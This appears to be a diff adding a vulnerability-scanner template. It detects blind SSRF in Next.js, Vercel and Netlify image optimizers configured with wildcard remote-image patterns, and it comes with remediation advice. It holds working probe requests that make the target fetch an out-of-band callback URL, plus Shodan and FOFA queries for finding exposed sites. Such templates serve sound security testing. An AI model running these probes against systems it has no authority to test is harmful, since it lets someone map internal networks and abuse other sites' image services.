@@ -1,0 +1,123 @@
+id: image-optimizer-remote-url-ssrf
+
+info:
+  name: Next.js / Vercel / Netlify Image Optimizer Wildcard Remote Patterns - Blind SSRF
+  author: pdneo
+  severity: medium
+  description: |
+    The image optimizer fetches any remote URL given in its url parameter because the remote image allowlist is a wildcard (Next.js images.remotePatterns hostname "**", or a catch-all Vercel images config or Netlify remote_images pattern). The optimizer is confirmed first from its own error for an invalid width, then made to fetch an out-of-band URL. On self-hosted Next.js the fetch comes from the application server, so it is blind SSRF into the server's network (Next.js 16 refuses private addresses unless images.dangerouslyAllowLocalIP is set). On Vercel and Netlify the platform's image service fetches the URL, which makes it an open image proxy billed to the site.
+  impact: |
+    Unauthenticated attackers can make the server or the platform image service send HTTP requests to arbitrary hosts, probe internal services from self-hosted Next.js, and serve attacker-chosen images from the site's origin.
+  remediation: |
+    Replace wildcard entries in images.remotePatterns (or the Vercel images / Netlify remote_images configuration) with the exact hostnames and path prefixes that host your images, and keep images.dangerouslyAllowLocalIP disabled.
+  reference:
+    - https://nextjs.org/docs/app/api-reference/components/image#remotepatterns
+    - https://github.com/vercel/next.js/blob/canary/packages/next/src/server/image-optimizer.ts
+    - https://www.slcyber.io/research/digging-for-ssrf-in-nextjs-apps
+    - https://vercel.com/docs/errors/INVALID_IMAGE_OPTIMIZE_REQUEST
+    - https://docs.netlify.com/build/image-cdn/overview/
+  classification:
+    cpe: cpe:2.3:a:vercel:next.js:*:*:*:*:*:*:*:*
+  metadata:
+    max-request: 6
+    vendor: vercel
+    product: next.js
+    shodan-query: http.component:"Next.js"
+    fofa-query: body="/_next/static"
+  tags: nextjs,vercel,netlify,image,ssrf,oast,misconfig,vuln
+
+flow: |
+  if (http(1)) {
+    http(2);
+  } else if (http(3)) {
+    http(4);
+  } else if (http(5)) {
+    http(6);
+  }
+
+http:
+  # Next.js optimizer, self-hosted or served by Vercel: width 1 is never an allowed size
+  - method: GET
+    path:
+      - "{{BaseURL}}/_next/image?url=%2Ffavicon.ico&w=1&q=75"
+
+    matchers-condition: or
+    matchers:
+      - type: regex
+        part: body
+        internal: true
+        regex:
+          - '^"w" parameter \(width\) of 1 is not allowed'
+
+      - type: regex
+        part: header
+        internal: true
+        regex:
+          - '(?mi)^x-vercel-error: INVALID_IMAGE_OPTIMIZE_REQUEST'
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/_next/image?url=https://{{interactsh-url}}/a.png&w=640&q=75"
+
+    matchers-condition: or
+    matchers:
+      - type: dsl
+        name: nextjs
+        dsl:
+          - 'contains(interactsh_protocol, "http") && regex("^(The requested resource isn.t a valid image|.url. parameter is valid but upstream response)", body)'
+
+      - type: dsl
+        name: vercel
+        dsl:
+          - 'contains(interactsh_protocol, "http") && regex("(?mi)^x-vercel-error: (INVALID_IMAGE_OPTIMIZE_REQUEST|OPTIMIZED_EXTERNAL_IMAGE_)", header)'
+
+  # Vercel Build Output API image optimizer used by non-Next.js frameworks
+  - method: GET
+    path:
+      - "{{BaseURL}}/_vercel/image?url=%2Ffavicon.ico&w=1&q=75"
+
+    matchers:
+      - type: regex
+        part: header
+        internal: true
+        regex:
+          - '(?mi)^x-vercel-error: INVALID_IMAGE_OPTIMIZE_REQUEST'
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/_vercel/image?url=https://{{interactsh-url}}/a.png&w=640&q=75"
+
+    matchers:
+      - type: dsl
+        name: vercel
+        dsl:
+          - 'contains(interactsh_protocol, "http") && regex("(?mi)^x-vercel-error: (INVALID_IMAGE_OPTIMIZE_REQUEST|OPTIMIZED_EXTERNAL_IMAGE_)", header)'
+
+  # Netlify Image CDN, also used by Next.js, Astro and Nuxt sites on Netlify
+  - method: GET
+    path:
+      - "{{BaseURL}}/.netlify/images?url=%2Ffavicon.ico&w=1"
+
+    matchers-condition: and
+    matchers:
+      - type: regex
+        part: header
+        internal: true
+        regex:
+          - '(?mi)^server: Netlify'
+
+      - type: regex
+        part: header
+        internal: true
+        regex:
+          - '(?mi)^x-nf-request-id: '
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/.netlify/images?url=https://{{interactsh-url}}/a.png&w=640"
+
+    matchers:
+      - type: dsl
+        name: netlify
+        dsl:
+          - 'contains(interactsh_protocol, "http") && regex("(?mi)^server: Netlify", header)'
